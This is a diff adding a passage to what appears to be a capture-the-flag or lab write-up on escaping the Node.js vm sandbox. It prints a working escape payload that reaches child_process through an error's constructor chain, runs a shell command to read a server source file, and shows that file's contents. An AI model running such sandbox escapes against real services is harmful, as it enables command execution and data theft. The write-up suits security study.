@@ -115,6 +115,40 @@ Ill do some research on the vm module and find some POCs, and with the help of A
 > This is a docker container with no connection to anything, so there is no point in trying a reverse shell
 
 
-```p
+```javascript
+const error = new Error();
+error.name = Symbol();
+const f = async () => error.stack;
+const promise = f();
+
+promise.catch(e => {
+    const Error = e.constructor;
+    const Function = Error.constructor;
+    const f = new Function(
+        "return process.mainModule.require('child_process').execSync('cat /app/src/db.js').toString()"
+    );
+    console.log(f());
+});
 ```
+
+Ill look at the `db.js` file
+
+```python
+✓ Success
+
+--- Logs ---
+const { Pool } = require('pg')
+
+const pool = new Pool({
+  connectionString: process.env.DATABASE_URL,
+})
+
+pool.on('error', (err) => {
+  console.error('Unexpected DB pool error:', err.message)
+})
+
+module.exports = pool
+```
+
+
 
